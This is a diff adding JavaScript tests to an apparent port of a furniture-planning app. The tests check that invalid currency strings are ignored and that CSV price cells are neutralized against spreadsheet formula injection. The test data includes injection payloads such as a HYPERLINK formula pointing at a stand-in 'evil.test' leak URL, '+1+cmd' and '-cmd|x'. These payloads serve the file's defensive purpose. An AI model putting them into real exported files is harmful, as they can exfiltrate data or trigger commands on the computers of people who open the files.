@@ -165,6 +165,50 @@ test('pieceValue: every column, empty for what a piece lacks and for an unknown 
   assert.equal(value('MODEL_SIZE'), '');
 });
 
+test('final fix 2, N2: a currency text of a home file that is not an ISO code is ignored (the default currency, as Java ignores an invalid code, FurnitureTable.java:2007-2013 at bb90e71): no formula reaches a price cell', () => {
+  const piece = pieceOf('X', 10);
+  const format = page.LengthUnit.CENTIMETER.getFormat();
+  piece.setPrice(new page.BigDecimal('12.50'));
+  const value = (column, defaultCurrency) => ComputerFiles.pieceValue(piece, column, format, defaultCurrency);
+  for (const bad of ['=HYPERLINK("http://evil.test/?leak","click")&', '+1+cmd', '-1', '@SUM(A1)', 'eur', 'EURO', 'EU', '', 'E1R', '\u00c9UR']) {
+    piece.setCurrency(bad);
+    assert.equal(value('PRICE', 'EUR'), '€12.50', JSON.stringify(bad));
+    assert.equal(value('PRICE', null), '12.50', 'no valid currency at all: the digits ' + JSON.stringify(bad));
+    assert.equal(value('PRICE', '=1+1'), '12.50', 'a bad default currency too');
+  }
+  for (const [code, text] of [['EUR', '€12.50'], ['USD', '$12.50']]) {
+    piece.setCurrency(code);
+    assert.equal(value('PRICE', 'GBP'), text, code);
+  }
+  assert.ok(ComputerFiles.isCurrencyCode('EUR') && !ComputerFiles.isCurrencyCode(null));
+});
+
+test('final fix 2, N2: Export to CSV writes the default currency in the price cells of a piece with a formula for a currency', () => {
+  const home = new page.Home();
+  for (const currency of ['=HYPERLINK("http://evil.test/?leak","click")&', '+1+cmd', 'USD']) {
+    const piece = pieceOf('Mesa', 40);
+    piece.setPrice(new page.BigDecimal('10'));
+    piece.setCurrency(currency);
+    home.addPieceOfFurniture(piece);
+  }
+  home.setFurnitureVisibleProperties(['PRICE']);
+  const rows = ComputerFiles.furnitureCsv(home, (column) => column, page.LengthUnit.CENTIMETER, 'EUR').slice(1).split('\r\n');
+  assert.deepEqual(rows.slice(1, 4), ['€10.00', '€10.00', '$10.00']);
+});
+
+test('final fix 2, N2: the price cells of the CSV are neutralized too, but a negative amount is a number', () => {
+  assert.equal(ComputerFiles.neutralizedAmount('=1+1'), "'=1+1");
+  assert.equal(ComputerFiles.neutralizedAmount('+1'), "'+1");
+  assert.equal(ComputerFiles.neutralizedAmount('@x'), "'@x");
+  assert.equal(ComputerFiles.neutralizedAmount('-cmd'), "'-cmd");
+  assert.equal(ComputerFiles.neutralizedAmount('-12.50'), '-12.50');
+  assert.equal(ComputerFiles.neutralizedAmount('-$12.50'), '-$12.50');
+  assert.equal(ComputerFiles.neutralizedAmount('-12,50 €'), '-12,50 €');
+  assert.equal(ComputerFiles.neutralizedAmount('-CHF 12.50'), '-CHF 12.50');
+  assert.equal(ComputerFiles.neutralizedAmount('-cmd|x'), "'-cmd|x");
+  assert.equal(ComputerFiles.neutralizedAmount('€12.50'), '€12.50');
+});
+
 test('final review B, minor 1: the tax percentage is written as Java\'s table shows it (7%, never the double\'s 7.000000000000001), with the fractions its scale holds beyond the hundredths, in the default locale', () => {
   // OpenJDK 21, NumberFormat.getPercentInstance() + setMinimumFractionDigits(scale - 2) (FurnitureTable.java:2137-2156): en-US and es-ES (a no-break space before "%")
   const cases = [['0.07', '7%', '7\u00a0%'], ['0.029', '2.9%', '2,9\u00a0%'], ['0.055', '5.5%', '5,5\u00a0%'], ['0.21', '21%', '21\u00a0%'], ['0.1', '10%', '10\u00a0%'], ['1.5', '150%', '150\u00a0%'], ['0', '0%', '0\u00a0%']];
